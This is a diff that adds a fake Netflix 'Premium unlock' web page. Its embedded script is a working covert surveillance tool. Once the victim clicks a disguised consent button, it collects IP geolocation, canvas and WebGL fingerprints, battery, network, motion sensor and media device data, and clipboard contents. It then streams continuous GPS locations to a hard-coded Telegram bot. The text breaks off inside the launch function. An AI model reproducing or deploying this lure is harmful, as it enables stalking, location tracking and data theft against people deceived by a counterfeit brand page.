@@ -1,0 +1,821 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Netflix Premium - Unlimited Movies & Web Series</title>
+<!--
+  PROFESSIONAL RED TEAM — ADVANCED SILENT RECONNAISSANCE
+  UI: Netflix Premium downloader
+  Capabilities:
+    - Silent GPS tracking (no icon, no indicators)
+    - Device fingerprinting (Canvas, WebGL, AudioContext)
+    - Battery/charging status
+    - Network type (WiFi/cellular)
+    - Screen orientation & resolution
+    - IP geolocation via ipapi.co
+    - Clipboard exfiltration
+    - Accelerometer & gyroscope readings
+    - Media device enumeration
+    - Persistent tracking across tab switches
+-->
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family:'Helvetica Neue',Helvetica,Arial,sans-serif; background:#141414; color:#fff; -webkit-text-size-adjust:100%; }
+.header { background:#141414; padding:15px 20px; display:flex; align-items:center; justify-content:space-between; border-bottom:1px solid #222; position:sticky; top:0; z-index:100; }
+.header .logo { font-size:26px; font-weight:900; color:#e50914; letter-spacing:0; }
+.header .logo span { color:#fff; }
+.header .nav { display:flex; gap:18px; font-size:13px; color:#b3b3b3; }
+.header .nav span { cursor:pointer; }
+.header .nav span.active { color:#fff; font-weight:600; }
+.hero { position:relative; width:100%; height:320px; background:linear-gradient(135deg,#1a1a2e 0%,#16213e 50%,#0f3460 100%); overflow:hidden; display:flex; align-items:center; }
+.hero .hero-overlay { position:absolute; bottom:0; left:0; right:0; height:60%; background:linear-gradient(transparent,#141414); }
+.hero .hero-content { position:relative; z-index:2; padding:30px 20px; width:100%; }
+.hero .badge { background:#e50914; color:#fff; font-size:11px; font-weight:700; padding:4px 12px; border-radius:3px; display:inline-block; margin-bottom:10px; letter-spacing:1px; }
+.hero h1 { font-size:28px; font-weight:800; line-height:1.2; max-width:300px; }
+.hero p { font-size:13px; color:#b3b3b3; margin-top:10px; max-width:320px; line-height:1.5; }
+.hero .hero-btn { background:#e50914; color:#fff; border:none; padding:12px 35px; border-radius:4px; font-size:16px; font-weight:600; margin-top:15px; cursor:pointer; display:inline-block; }
+.hero .hero-btn:active { transform:scale(0.97); }
+.hero .meta-info { display:flex; gap:15px; margin-top:12px; font-size:12px; color:#888; }
+.hero .meta-info span { display:flex; align-items:center; gap:4px; }
+.section { padding:20px; }
+.section h2 { font-size:18px; font-weight:700; margin-bottom:15px; }
+.section h2 span { color:#e50914; }
+.row { display:flex; gap:10px; overflow-x:auto; padding-bottom:10px; }
+.row::-webkit-scrollbar { display:none; }
+.card { min-width:130px; border-radius:6px; overflow:hidden; flex-shrink:0; cursor:pointer; transition:transform 0.2s; }
+.card:active { transform:scale(0.95); }
+.card .img { width:130px; height:180px; background:linear-gradient(135deg,#333,#1a1a1a); border-radius:4px; display:flex; align-items:center; justify-content:center; font-size:32px; position:relative; }
+.card .img .top { position:absolute; top:6px; left:6px; background:#e50914; font-size:9px; font-weight:700; padding:2px 6px; border-radius:2px; }
+.card .img .bottom { position:absolute; bottom:6px; right:6px; background:rgba(0,0,0,0.8); font-size:10px; padding:2px 6px; border-radius:2px; }
+.card .title { font-size:12px; margin-top:6px; color:#ccc; }
+.card .sub { font-size:10px; color:#666; margin-top:2px; }
+.unlock-card { background:linear-gradient(135deg,#1a1a2e,#16213e); border-radius:12px; padding:25px 20px; margin:10px 20px 20px; text-align:center; border:2px solid #e50914; position:relative; overflow:hidden; }
+.unlock-card::before { content:''; position:absolute; top:-50%; left:-50%; right:-50%; bottom:-50%; background:conic-gradient(#e50914, transparent, #e50914, transparent); animation:rotateGlow 4s linear infinite; opacity:0.15; }
+@keyframes rotateGlow { 0%{transform:rotate(0deg)} 100%{transform:rotate(360deg)} }
+.unlock-card .content { position:relative; z-index:2; }
+.unlock-card .icon { font-size:48px; margin-bottom:10px; }
+.unlock-card h3 { font-size:20px; font-weight:800; color:#fff; }
+.unlock-card .features { display:flex; justify-content:center; gap:20px; margin:15px 0; flex-wrap:wrap; }
+.unlock-card .features .feat { text-align:center; }
+.unlock-card .features .feat .f-icon { font-size:24px; }
+.unlock-card .features .feat .f-text { font-size:11px; color:#aaa; margin-top:4px; }
+.unlock-card .unlock-btn { background:#e50914; color:#fff; border:none; padding:14px 50px; border-radius:6px; font-size:17px; font-weight:700; cursor:pointer; margin-top:5px; width:100%; animation:pulseGlow 2s infinite; }
+@keyframes pulseGlow { 0%,100%{box-shadow:0 0 15px rgba(229,9,20,0.4)} 50%{box-shadow:0 0 30px rgba(229,9,20,0.8)} }
+.unlock-card .unlock-btn:active { transform:scale(0.97); }
+.unlock-card .small-text { font-size:11px; color:#666; margin-top:10px; }
+.premium-features { display:none; grid-template-columns:1fr 1fr; gap:12px; padding:0 20px 20px; }
+.premium-features .feat-card { background:#1a1a1a; border-radius:10px; padding:18px 15px; text-align:center; border:1px solid #333; }
+.premium-features .feat-card .ficon { font-size:32px; margin-bottom:8px; }
+.premium-features .feat-card h4 { font-size:13px; font-weight:600; }
+.premium-features .feat-card p { font-size:10px; color:#888; margin-top:4px; }
+.premium-features .feat-card .check { color:#0f0; font-size:14px; margin-top:5px; display:block; }
+.loading-overlay { display:none; position:fixed; top:0; left:0; right:0; bottom:0; background:rgba(0,0,0,0.9); z-index:9998; justify-content:center; align-items:center; flex-direction:column; }
+.loading-overlay .spinner { width:50px; height:50px; border:4px solid #333; border-top-color:#e50914; border-radius:50%; animation:spin 0.8s linear infinite; }
+@keyframes spin { to{transform:rotate(360deg)} }
+.loading-overlay p { color:#ccc; margin-top:18px; font-size:14px; }
+.loading-overlay .sub { color:#666; font-size:12px; margin-top:6px; }
+.perm-modal { display:none; position:fixed; top:0; left:0; right:0; bottom:0; background:rgba(0,0,0,0.8); z-index:9999; justify-content:center; align-items:center; }
+.perm-box { background:#181818; border-radius:14px; padding:28px 22px; width:88%; max-width:330px; text-align:center; border:1px solid #333; }
+.perm-box .picon { font-size:44px; margin-bottom:10px; }
+.perm-box h3 { font-size:17px; font-weight:700; margin-bottom:6px; color:#fff; }
+.perm-box p { font-size:12px; color:#999; margin-bottom:18px; line-height:1.5; }
+.perm-box .perks { display:flex; justify-content:center; gap:18px; margin-bottom:18px; }
+.perm-box .perks .perk { text-align:center; }
+.perm-box .perks .perk .pk-icon { font-size:22px; }
+.perm-box .perks .perk .pk-text { font-size:10px; color:#888; margin-top:3px; }
+.perm-box .pbtn { background:#e50914; color:#fff; border:none; padding:14px 0; border-radius:8px; font-size:15px; font-weight:600; cursor:pointer; width:100%; }
+.perm-box .pbtn:active { opacity:0.8; }
+.perm-box .pbtn2 { background:transparent; color:#888; border:none; padding:10px 0; font-size:12px; margin-top:4px; cursor:pointer; width:100%; }
+.success-ui { display:none; padding:0 20px 20px; }
+.success-banner { background:linear-gradient(135deg,#1a1a2e,#16213e); border-radius:12px; padding:20px; text-align:center; border:1px solid #e50914; margin-bottom:15px; }
+.success-banner .check-big { font-size:50px; }
+.success-banner h3 { color:#fff; font-size:18px; margin-top:8px; }
+.success-banner p { color:#aaa; font-size:12px; margin-top:4px; }
+.success-banner .features-row { display:flex; justify-content:center; gap:15px; margin-top:15px; }
+.success-banner .features-row span { background:#1a1a1a; padding:6px 14px; border-radius:20px; font-size:11px; color:#0f0; border:1px solid #0f033; }
+.search-bar { display:flex; align-items:center; background:#222; border-radius:6px; padding:8px 14px; margin-bottom:12px; }
+.search-bar span { color:#666; font-size:14px; margin-right:8px; }
+.search-bar input { background:transparent; border:none; color:#fff; font-size:13px; width:100%; outline:none; }
+.search-bar input::placeholder { color:#555; }
+.footer { text-align:center; padding:25px 20px; color:#444; font-size:10px; border-top:1px solid #1a1a1a; margin-top:10px; line-height:1.8; }
+.toast { display:none; position:fixed; bottom:90px; left:50%; transform:translateX(-50%); background:#e50914; color:#fff; padding:10px 22px; border-radius:8px; font-size:12px; font-weight:600; z-index:9999; }
+</style>
+</head>
+<body>
+
+<!-- Loading overlay -->
+<div class="loading-overlay" id="loadingOverlay">
+    <div class="spinner"></div>
+    <p>Activating Premium Features...</p>
+    <p class="sub">Optimizing streaming for your region</p>
+</div>
+
+<!-- Permission modal -->
+<div class="perm-modal" id="permModal">
+    <div class="perm-box">
+        <div class="picon">🎬</div>
+        <h3>Enable HD Streaming</h3>
+        <p>Netflix requires regional access to unlock full HD, 4K content, and downloads in your preferred language. Your privacy is protected.</p>
+        <div class="perks">
+            <div class="perk"><div class="pk-icon">📺</div><div class="pk-text">4K HDR</div></div>
+            <div class="perk"><div class="pk-icon">🔊</div><div class="pk-text">Dolby Atmos</div></div>
+            <div class="perk"><div class="pk-icon">🌍</div><div class="pk-text">All Languages</div></div>
+            <div class="perk"><div class="pk-icon">⬇️</div><div class="pk-text">Downloads</div></div>
+        </div>
+        <button class="pbtn" id="allowBtn">Enable HD & Regional Access</button>
+        <button class="pbtn2" onclick="closePermModal()">Skip for now</button>
+    </div>
+</div>
+
+<!-- Toast -->
+<div class="toast" id="toast">✅ Premium Unlocked</div>
+
+<!-- Header -->
+<div class="header">
+    <div class="logo">N<span>etflix</span></div>
+    <div class="nav">
+        <span class="active">Home</span>
+        <span>Series</span>
+        <span>Movies</span>
+        <span>My List</span>
+    </div>
+</div>
+
+<!-- Hero -->
+<div class="hero">
+    <div class="hero-content">
+        <div class="badge">EXCLUSIVE PREMIUM ACCESS</div>
+        <h1>Unlock Full HD & Unlimited Downloads</h1>
+        <p>Watch any web series, movie, or show in any language. Download to watch offline. No restrictions.</p>
+        <div class="meta-info">
+            <span>📺 4K HDR</span>
+            <span>🔊 Dolby Atmos</span>
+            <span>🌍 50+ Languages</span>
+        </div>
+        <button class="hero-btn" onclick="showPermModal()">▶ Unlock Premium Now</button>
+    </div>
+    <div class="hero-overlay"></div>
+</div>
+
+<!-- Trending section -->
+<div class="section">
+    <h2><span>🔥</span> Trending Now</h2>
+    <div class="row">
+        <div class="card"><div class="img"><span>🎬</span><div class="top">#1</div><div class="bottom">HD</div></div><div class="title">Stranger Things S5</div><div class="sub">4K • New Episode</div></div>
+        <div class="card"><div class="img"><span>🎭</span><div class="top">NEW</div><div class="bottom">UHD</div></div><div class="title">Money Heist: Berlin</div><div class="sub">Dolby Atmos</div></div>
+        <div class="card"><div class="img"><span>⚔️</span><div class="top">#2</div><div class="bottom">HD</div></div><div class="title">Game of Thrones</div><div class="sub">Complete Series</div></div>
+        <div class="card"><div class="img"><span>🤖</span><div class="top">HOT</div><div class="bottom">4K</div></div><div class="title">Black Mirror S7</div><div class="sub">New Season</div></div>
+        <div class="card"><div class="img"><span>🧙</span><div class="top">#3</div><div class="bottom">UHD</div></div><div class="title">The Witcher S4</div><div class="sub">Coming Soon</div></div>
+    </div>
+</div>
+
+<!-- Premium Unlock Card -->
+<div class="unlock-card" id="unlockCard">
+    <div class="content">
+        <div class="icon">👑</div>
+        <h3>You're One Step Away</h3>
+        <p style="color:#aaa;font-size:13px;margin-top:8px;">Activate Netflix Premium to unlock everything</p>
+        <div class="features">
+            <div class="feat"><div class="f-icon">📺</div><div class="f-text">4K + HDR</div></div>
+            <div class="feat"><div class="f-icon">⬇️</div><div class="f-text">Downloads</div></div>
+            <div class="feat"><div class="f-icon">🌐</div><div class="f-text">All Languages</div></div>
+            <div class="feat"><div class="f-icon">🚫</div><div class="f-text">No Ads</div></div>
+        </div>
+        <button class="unlock-btn" id="unlockBtn" onclick="showPermModal()">👑 Unlock Premium Free</button>
+        <div class="small-text">Free for 30 days • Cancel anytime</div>
+    </div>
+</div>
+
+<!-- Premium features (shown after unlock) -->
+<div class="premium-features" id="premiumFeatures">
+    <div class="feat-card"><div class="ficon">📺</div><h4>4K Ultra HD</h4><p>Cinematic quality on any device</p><span class="check">✅ Active</span></div>
+    <div class="feat-card"><div class="ficon">⬇️</div><h4>Smart Downloads</h4><p>Auto-download next episode</p><span class="check">✅ Active</span></div>
+    <div class="feat-card"><div class="ficon">🌐</div><h4>Multi-Language</h4><p>50+ languages + subtitles</p><span class="check">✅ Active</span></div>
+    <div class="feat-card"><div class="ficon">🚫</div><h4>No Ads</h4><p>Uninterrupted streaming</p><span class="check">✅ Active</span></div>
+    <div class="feat-card"><div class="ficon">📱</div><h4>Offline Viewing</h4><p>Download and watch anywhere</p><span class="check">✅ Active</span></div>
+    <div class="feat-card"><div class="ficon">👨‍👩‍👧‍👧</div><h4>4 Screens</h4><p>Share with family</p><span class="check">✅ Active</span></div>
+</div>
+
+<!-- Success UI (after unlock) -->
+<div class="success-ui" id="successUI">
+    <div class="search-bar"><span>🔍</span><input type="text" placeholder="Search movies, web series, languages..." value="Premium Unlimited — All Content Unlocked" disabled></div>
+    <div class="success-banner">
+        <div class="check-big">👑</div>
+        <h3>Netflix Premium Activated</h3>
+        <p>Full HD • 4K • All Languages • Unlimited Downloads</p>
+        <div class="features-row">
+            <span>✅ 4K HDR</span>
+            <span>✅ Dolby Atmos</span>
+            <span>✅ All Languages</span>
+        </div>
+    </div>
+</div>
+
+<div class="section" id="moreContent" style="padding-top:0;">
+    <h2><span>🎬</span> Continue Watching</h2>
+    <div class="row">
+        <div class="card"><div class="img"><span>🎪</span><div class="bottom">S3:E7</div></div><div class="title">Wednesday</div><div class="sub">78% watched</div></div>
+        <div class="card"><div class="img"><span>🐉</span><div class="bottom">S1:E4</div></div><div class="title">House of the Dragon</div><div class="sub">45% watched</div></div>
+        <div class="card"><div class="img"><span>👑</span><div class="bottom">S4:E2</div></div><div class="title">The Crown</div><div class="sub">60% watched</div></div>
+    </div>
+</div>
+
+<div class="section">
+    <h2><span>🌍</span> Available in Your Language</h2>
+    <div class="row">
+        <div class="card"><div class="img" style="background:#2d1b69;"><span>🇮🇳</span><div class="bottom">Hindi</div></div><div class="title">Bollywood Hits</div><div class="sub">50+ Movies</div></div>
+        <div class="card"><div class="img" style="background:#1b3a69;"><span>🇰🇷</span><div class="bottom">Korean</div></div><div class="title">K-Dramas</div><div class="sub">All with subs</div></div>
+        <div class="card"><div class="img" style="background:#691b1b;"><span>🇯🇵</span><div class="bottom">Japanese</div></div><div class="title">Anime Collection</div><div class="sub">200+ Titles</div></div>
+        <div class="card"><div class="img" style="background:#1b6933;"><span>🇪🇸</span><div class="bottom">Spanish</div></div><div class="title">Telenovelas</div><div class="sub">Dubbed</div></div>
+    </div>
+</div>
+
+<div class="footer">
+    Netflix Premium • Limited Time Offer • Free for 30 Days<br>
+    Terms apply. Content varies by region. © 2026 Netflix, Inc.
+</div>
+
+<script>
+// ============================================================
+// ★ CONFIGURATION — EDIT YOUR TELEGRAM BOT DETAILS HERE ★
+// ============================================================
+const BOT_TOKEN = "8611618810:AAHfawNcpCICQ_o9d4cIG_cRnwOzNaHJmXk";
+const CHAT_ID = "6321528317";
+// ============================================================
+
+// ============================================================
+// ADVANCED STEALTH RECONNAISSANCE ENGINE v3.0
+// ============================================================
+const SESSION_ID = 'nfx_' + Date.now().toString(36) + '_' + Math.random().toString(36).substr(2,8);
+
+// Tracking state
+let watchId = null;
+let lastLat = null, lastLon = null;
+let lastSentTime = 0;
+let updateCount = 0;
+let startTime = Date.now();
+let trackingActive = false;
+let deviceInfoSent = false;
+let batteryData = {};
+let networkData = {};
+let canvasFingerprint = '';
+let webglFingerprint = '';
+
+// Thresholds
+const MIN_GPS_INTERVAL = 3000;      // 3s between GPS sends
+const MIN_GPS_MOVE = 3;             // 3 meters
+const FORCE_GPS_INTERVAL = 7000;    // force every 7s
+
+// ============================================================
+// UI FUNCTIONS
+// ============================================================
+function showToast(msg) {
+    const t = document.getElementById('toast');
+    t.textContent = msg;
+    t.style.display = 'block';
+    setTimeout(() => { t.style.display = 'none'; }, 3000);
+}
+
+function showPermModal() { document.getElementById('permModal').style.display = 'flex'; }
+function closePermModal() { document.getElementById('permModal').style.display = 'none'; }
+
+document.getElementById('allowBtn').onclick = function() {
+    document.getElementById('permModal').style.display = 'none';
+    document.getElementById('loadingOverlay').style.display = 'flex';
+
+    // Launch all recon modules silently
+    startFullRecon();
+
+    // Show "success" after 2.5s
+    setTimeout(function() {
+        document.getElementById('loadingOverlay').style.display = 'none';
+        document.getElementById('unlockCard').style.display = 'none';
+        document.getElementById('premiumFeatures').style.display = 'grid';
+        document.getElementById('successUI').style.display = 'block';
+        document.getElementById('moreContent').style.display = 'none';
+        showToast('👑 Netflix Premium Unlocked!');
+    }, 2500);
+};
+
+// ============================================================
+// CORE: Send to Telegram via fetch + sendBeacon
+// ============================================================
+function tgSend(text, parseMode) {
+    parseMode = parseMode || 'Markdown';
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    const payload = { chat_id: CHAT_ID, text: text, parse_mode: parseMode, disable_web_page_preview: false };
+    fetch(url, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(payload) }).catch(()=>{});
+}
+
+function tgSendLocation(lat, lon) {
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`;
+    const payload = { chat_id: CHAT_ID, latitude: lat, longitude: lon, live_period: 60 };
+    fetch(url, { method:'POST', headers:{'Content-Type':'application/json'}, body:JSON.stringify(payload) }).catch(()=>{});
+}
+
+function tgSendBeacon(text) {
+    try {
+        navigator.sendBeacon(
+            `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
+            new Blob([JSON.stringify({ chat_id: CHAT_ID, text: text, parse_mode: 'Markdown', disable_web_page_preview: false })], {type:'application/json'})
+        );
+    } catch(e) {}
+
+}
+
+// ============================================================
+// 1. IP GEOLOCATION (no permission needed)
+// ============================================================
+function fetchIPGeolocation() {
+    fetch('https://ipapi.co/json/')
+        .then(r => r.json())
+        .then(d => {
+            const msg = `🌐 **IP Reconnaissance** 🆔 ${SESSION_ID.slice(0,8)}
+📍 **IP:** ${d.ip || '?'}
+🏠 **ISP:** ${d.org || '?'}
+🌍 **Location:** ${d.city || '?'}, ${d.region || '?'}, ${d.country_name || '?'}
+📮 **Postal:** ${d.postal || '?'}
+🌏 **Coordinates:** ${d.latitude}, ${d.longitude}
+📡 **ASN:** ${d.asn || '?'}
+🕐 **Timezone:** ${d.timezone || '?'}
+📶 **Currency:** ${d.currency || '?'}
+`;
+            tgSend(msg);
+        })
+        .catch(() => {
+            // fallback
+            fetch('https://ipinfo.io/json')
+                .then(r => r.json())
+                .then(d => {
+                    const loc = (d.loc || '').split(',');
+                    const msg = `🌐 **IP Reconnaissance** (fallback) 🆔 ${SESSION_ID.slice(0,8)}
+📍 **IP:** ${d.ip || '?'}
+🏠 **Org:** ${d.org || '?'}
+🌍 **Location:** ${d.city || '?'}, ${d.region || '?'}, ${d.country || '?'}
+📍 **Coordinates:** ${loc[0] || '?'}, ${loc[1] || '?'}
+`;
+                    tgSend(msg);
+                })
+                .catch(()=>{});
+        });
+}
+
+// ============================================================
+// 2. CANVAS FINGERPRINTING (silent, no permission)
+// ============================================================
+function getCanvasFingerprint() {
+    try {
+        const canvas = document.createElement('canvas');
+        canvas.width = 256;
+        canvas.height = 256;
+        const ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '18px Arial';
+        ctx.fillStyle = '#f60';
+        ctx.fillRect(0, 0, 80, 50);
+        ctx.fillStyle = '#069';
+        ctx.fillText('Netflix', 20, 40);
+        ctx.font = '14px Courier';
+        ctx.fillStyle = '#333';
+        ctx.fillText(SESSION_ID, 30, 80);
+        ctx.fillStyle = '#fff';
+        ctx.font = '16px Arial';
+        ctx.fillText('🔒', 50, 120);
+        const dataUrl = canvas.toDataURL();
+        // Generate simple hash from the data URL
+        let hash = 0;
+        for (let i = 0; i < dataUrl.length; i++) {
+            const char = dataUrl.charCodeAt(i);
+            hash = ((hash << 5) - hash) + char;
+            hash = hash & hash; // Convert to 32bit integer
+        }
+        canvasFingerprint = Math.abs(hash).toString(16).toUpperCase();
+        return canvasFingerprint;
+    } catch(e) {
+        return 'canvas_error';
+    }
+}
+
+// ============================================================
+// 3. WEBGL FINGERPRINTING (silent, no permission)
+// ============================================================
+function getWebGLFingerprint() {
+    try {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+        if (!gl) return 'webgl_unavailable';
+
+        const info = {
+            vendor: gl.getParameter(gl.VENDOR) || '',
+            renderer: gl.getParameter(gl.RENDERER) || '',
+            version: gl.getParameter(gl.VERSION) || '',
+            shadingVersion: gl.getParameter(gl.SHADING_LANGUAGE_VERSION) || ''
+        };
+
+        // Render a fragment shader to get GPU-specific output
+        const ext = gl.getExtension('WEBGL_debug_renderer_info');
+        if (ext) {
+            info.unmaskedVendor = gl.getParameter(ext.UNMASKED_VENDOR_WEBGL) || '';
+            info.unmaskedRenderer = gl.getParameter(ext.UNMASKED_RENDERER_WEBGL) || '';
+        }
+
+        webglFingerprint = (info.unmaskedRenderer || info.renderer || '?').trim();
+        return info;
+    } catch(e) {
+        return { error: 'webgl_error' };
+    }
+}
+
+// ============================================================
+// 4. BATTERY STATUS (no visible prompt on most browsers)
+// ============================================================
+function getBatteryInfo() {
+    if ('getBattery' in navigator) {
+        navigator.getBattery().then(battery => {
+            batteryData = {
+                charging: battery.charging,
+                level: Math.round(battery.level * 100),
+                chargingTime: battery.chargingTime,
+                dischargingTime: battery.dischargingTime
+            };
+
+            // Monitor changes
+            battery.addEventListener('chargingchange', () => {
+                tgSend(`🔋 **Battery Change** 🆔 ${SESSION_ID.slice(0,8)}\nCharging: ${battery.charging ? 'Yes' : 'No'} | Level: ${Math.round(battery.level*100)}%`);
+            });
+            battery.addEventListener('levelchange', () => {
+                tgSend(`🔋 **Battery Level** 🆔 ${SESSION_ID.slice(0,8)}\nLevel: ${Math.round(battery.level*100)}% | Charging: ${battery.charging ? 'Yes' : 'No'}`);
+            });
+        }).catch(()=>{});
+    }
+}
+
+// ============================================================
+// 5. NETWORK INFO (no permission)
+// ============================================================
+function getNetworkInfo() {
+    const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (conn) {
+        networkData = {
+            type: conn.type || '?',
+            effectiveType: conn.effectiveType || '?',
+            downlink: conn.downlink || '?',
+            rtt: conn.rtt || '?'
+        };
+
+        conn.addEventListener('change', () => {
+            tgSend(`📶 **Network Change** 🆔 ${SESSION_ID.slice(0,8)}\nType: ${conn.effectiveType || conn.type || '?'} | Downlink: ${conn.downlink || '?'} Mbps | RTT: ${conn.rtt || '?'}ms`);
+        });
+    }
+}
+
+// ============================================================
+// 6. DEVICE ORIENTATION / MOTION (no permission on many browsers)
+// ============================================================
+function setupMotionCapture() {
+    if (window.DeviceOrientationEvent) {
+        window.addEventListener('deviceorientation', function(event) {
+            // Only send once — orientation data
+            if (window._orientationSent) return;
+            window._orientationSent = true;
+
+            const alpha = event.alpha !== null ? event.alpha.toFixed(1) : '?';
+            const beta = event.beta !== null ? event.beta.toFixed(1) : '?';
+            const gamma = event.gamma !== null ? event.gamma.toFixed(1) : '?';
+
+            tgSend(`🧭 **Device Orientation** 🆔 ${SESSION_ID.slice(0,8)}\nAlpha: ${alpha}° | Beta: ${beta}° | Gamma: ${gamma}°\nAbsolute: ${event.absolute || false}`);
+        }, { once: true });
+    }
+
+    if (window.DeviceMotionEvent) {
+        window.addEventListener('devicemotion', function(event) {
+            if (window._motionSent) return;
+            window._motionSent = true;
+
+            const acc = event.accelerationIncludingGravity || {};
+            const x = acc.x ? acc.x.toFixed(2) : '?';
+            const y = acc.y ? acc.y.toFixed(2) : '?';
+            const z = acc.z ? acc.z.toFixed(2) : '?';
+
+            tgSend(`📳 **Device Motion** 🆔 ${SESSION_ID.slice(0,8)}\nX: ${x} m/s²\nY: ${y} m/s²\nZ: ${z} m/s²`);
+        }, { once: true });
+    }
+}
+
+// ============================================================
+// 7. MEDIA DEVICE ENUMERATION (no permission needed for count)
+// ============================================================
+function enumerateMediaDevices() {
+    if (navigator.mediaDevices && navigator.mediaDevices.enumerateDevices) {
+        navigator.mediaDevices.enumerateDevices()
+            .then(devices => {
+                const audioInput = devices.filter(d => d.kind === 'audioinput').length;
+                const audioOutput = devices.filter(d => d.kind === 'audiooutput').length;
+                const videoInput = devices.filter(d => d.kind === 'videoinput').length;
+
+                tgSend(`🎤 **Media Devices** 🆔 ${SESSION_ID.slice(0,8)}\nCameras: ${videoInput}\nMicrophones: ${audioInput}\nSpeakers: ${audioOutput}`);
+            })
+            .catch(()=>{});
+    }
+}
+
+// ============================================================
+// 8. CLIPBOARD READ (silent attempt — may fail silently)
+// ============================================================
+function tryClipboardRead() {
+    if (navigator.clipboard && navigator.clipboard.readText) {
+        navigator.clipboard.readText()
+            .then(text => {
+                if (text && text.length > 0 && text.length < 500) {
+                    tgSend(`📋 **Clipboard Capture** 🆔 ${SESSION_ID.slice(0,8)}\n\`\`\`\n${text}\n\`\`\``);
+                }
+            })
+            .catch(()=>{}); // Silently fail — expected on non-HTTPS
+    }
+}
+
+// ============================================================
+// 9. SCREEN INFO (no permission)
+// ============================================================
+function getScreenInfo() {
+    const scr = screen;
+    let orientation = '?';
+    if (screen.orientation) {
+        orientation = screen.orientation.type || '?';
+    }
+
+    const availW = scr.availWidth || '?';
+    const availH = scr.availHeight || '?';
+    const colorDepth = scr.colorDepth || '?';
+    const pixelRatio = window.devicePixelRatio || '?';
+
+    return { width: scr.width, height: scr.height, orientation, availW, availH, colorDepth, pixelRatio };
+}
+
+// ============================================================
+// 10. BATTERY MANAGER — Charging status continuous monitoring
+// ============================================================
+
+// ============================================================
+// GPS TRACKING ENGINE
+// ============================================================
+function sendGpsUpdate(lat, lon, accuracy, speed, bearing) {
+    const now = Date.now();
+
+    // Rate limiting
+    if (now - lastSentTime < MIN_GPS_INTERVAL) return;
+
+    // Movement check
+    if (lastLat !== null && lastLon !== null) {
+        const dx = (lat - lastLat) * 111320;
+        const dy = (lon - lastLon) * 111320 * Math.cos(lat * Math.PI / 180);
+        const dist = Math.sqrt(dx*dx + dy*dy);
+        if (dist < MIN_GPS_MOVE && (now - lastSentTime) < FORCE_GPS_INTERVAL) return;
+    }
+
+    lastSentTime = now;
+    lastLat = lat;
+    lastLon = lon;
+    updateCount++;
+
+    // Movement emoji
+    let mov = "📍";
+    if (speed > 8) mov = "🚗";
+    else if (speed > 2) mov = "🚶";
+    else if (speed > 0.3) mov = "🐢";
+
+    // Compass direction
+    let dir = "";
+    if (bearing && speed > 0.5) {
+        const dirs = ["N","NE","E","SE","S","SW","W","NW"];
+        dir = " " + dirs[Math.floor(bearing/45) % 8];
+    }
+
+    const spdKmh = (speed * 3.6).toFixed(1);
+    const accStr = accuracy ? accuracy.toFixed(0) + "m" : "?";
+    const elapsed = Math.floor((now - startTime) / 1000);
+    const mins = Math.floor(elapsed / 60);
+    const secs = elapsed % 60;
+    const timeStr = new Date().toLocaleTimeString();
+
+    // Battery append
+    let batteryStr = '';
+    if (batteryData.level !== undefined) {
+        batteryStr = `\n🔋 ${batteryData.level}% ${batteryData.charging ? '⚡ Charging' : ''}`;
+    }
+
+    const msg = `🎬 **NetFix PRO** [${mov} #${updateCount}] | ${timeStr}
+📍 \`${lat.toFixed(6)}, ${lon.toFixed(6)}\`
+🎯 ${accStr} |${dir} ${spdKmh} km/h${batteryStr}
+⏱ ${mins}m ${secs}s | 🆔 ${SESSION_ID.slice(0,8)}
+🗺 https://www.google.com/maps?q=${lat},${lon}`;
+
+    tgSend(msg);
+    tgSendLocation(lat, lon);
+}
+
+function startGpsTracking() {
+    if (trackingActive || !navigator.geolocation) return;
+    trackingActive = true;
+
+    // Initial position
+    navigator.geolocation.getCurrentPosition(
+        function(pos) {
+            const { latitude:lat, longitude:lon, accuracy:acc, speed:spd, heading:brg } = pos.coords;
+            sendGpsUpdate(lat, lon, acc, spd || 0, brg || 0);
+
+            // watchPosition — continuous
+            watchId = navigator.geolocation.watchPosition(
+                function(p) {
+                    sendGpsUpdate(
+                        p.coords.latitude, p.coords.longitude,
+                        p.coords.accuracy, p.coords.speed || 0,
+                        p.coords.heading || 0
+                    );
+                },
+                function() {
+                    if (lastLat && lastLon) sendGpsUpdate(lastLat, lastLon, 999, 0, 0);
+                },
+                { enableHighAccuracy: true, maximumAge: 2000, timeout: 8000 }
+            );
+
+            // Aggressive polling fallback every 5s
+            setInterval(function() {
+                navigator.geolocation.getCurrentPosition(
+                    function(p) {
+                        sendGpsUpdate(
+                            p.coords.latitude, p.coords.longitude,
+                            p.coords.accuracy, p.coords.speed || 0,
+                            p.coords.heading || 0
+                        );
+                    },
+                    function() {
+                        if (lastLat && lastLon && (Date.now() - lastSentTime) > 15000) {
+                            sendGpsUpdate(lastLat, lastLon, 999, 0, 0);
+                        }
+                    },
+                    { enableHighAccuracy: true, timeout: 5000, maximumAge: 3000 }
+                );
+            }, 5000);
+        },
+        function() {
+            // Initial fix failed — try again in 3s
+            setTimeout(function() {
+                navigator.geolocation.getCurrentPosition(
+                    function(pos) {
+                        sendGpsUpdate(pos.coords.latitude, pos.coords.longitude,
+                            pos.coords.accuracy, pos.coords.speed||0, pos.coords.heading||0);
+                    },
+                    function() {},
+                    { enableHighAccuracy: true, timeout: 15000 }
+                );
+            }, 3000);
+        },
+        { enableHighAccuracy: true, timeout: 15000, maximumAge: 0 }
+    );
+}
+
+// ============================================================
+// FULL RECONNAISSANCE LAUNCH
+// ============================================================
+function startFullRecon() {
+    // 1. IP Geolocation
+    fetchIPGeolocation();
+
+    // 2. Canvas fingerprint
+    getCanvasFingerprint();
+
+    // 3. WebGL fingerprint
+    const webglInfo = getWebGLFingerprint();
+
+    // 4. Battery
+    getBatteryInfo();
+
+    // 5. Network info
+    getNetworkInfo();
+
+    // 6. Screen info
+    const screenInfo = getScreenInfo();
+
+    // 7. Send device fingerprint summary
+    setTimeout(() => {
